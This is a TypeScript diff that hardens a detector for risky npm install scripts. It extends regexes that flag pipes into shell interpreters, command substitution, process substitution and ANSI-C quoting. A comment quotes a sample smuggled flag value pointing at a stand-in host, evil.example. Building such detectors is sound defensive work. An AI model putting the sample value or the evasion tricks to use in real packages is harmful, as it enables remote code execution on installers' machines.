@@ -101,7 +101,7 @@ export function buildCorpus(texts: Record<string, string>): string {
  * second, hostile command through the same script.
  */
 const MAX_INSTALL_FLAGS = 24;
-const INSTALL_FLAG = String.raw`(?:\s+--[\w-]+(?:=\S+)?)`;
+const INSTALL_FLAG = String.raw`(?:\s+--[\w-]+(?:=[\w.+~/-]+)?)`;
 
 const BENIGN_INSTALL_COMMANDS: RegExp[] = [
   /^node-gyp\s+rebuild(?:\s+--(?:release|debug)){0,4}$/i,
@@ -119,7 +119,7 @@ const BENIGN_INSTALL_COMMANDS: RegExp[] = [
  * arbitrary fetch or execution, and the anchored command patterns alone would
  * not notice (`prebuild-install --tag-prefix=https://evil.example/x`).
  */
-const UNSAFE_IN_BENIGN = /:\/\/|\$\(|`|\$\{/;
+const UNSAFE_IN_BENIGN = /:\/\/|\$\(|`|\$\{|<\(|>\(|\$'/;
 
 /** True for a shell pipe (`|`) but not logical-or (`||`). */
 function scriptIncludesPipe(script: string): boolean {
@@ -183,14 +183,14 @@ export function networkScriptReason(script: string): string | null {
   // download half is not a tool we recognise. `||` is logical-or, not a pipe.
   // The interpreter may be path-qualified (`| /bin/sh`) or a Windows `.exe`.
   if (
-    /\|\s*(?:[A-Za-z]:)?[\\/]?(?:[\w.\-]+[\\/])*(?:env\s+)?(?:busybox(?:\s+sh)?|sh|bash|zsh|dash|node|python[0-9.]*|perl|ruby|powershell|pwsh|cmd)(?:\.exe)?\b/i.test(
+    /\|&?\s*(?:(?:sudo|xargs)\s+)*(?:[A-Za-z]:)?[\\/]?(?:[\w.\-]+[\\/])*(?:env\s+)?(?:busybox(?:\s+sh)?|sh|bash|zsh|dash|node|python[0-9.]*|perl|ruby|powershell|pwsh|cmd)(?:\.exe)?\b/i.test(
       script.replace(/\|\|/g, "  "),
     )
   ) {
     return "pipes into an interpreter";
   }
   // Command substitution can fetch or execute without any tool we recognise.
-  if (/`|\$\(/.test(script)) return "contains a command substitution";
+  if (/`|\$\(|<\(|>\(|\$'/.test(script)) return "contains a command substitution";
   return null;
 }
 
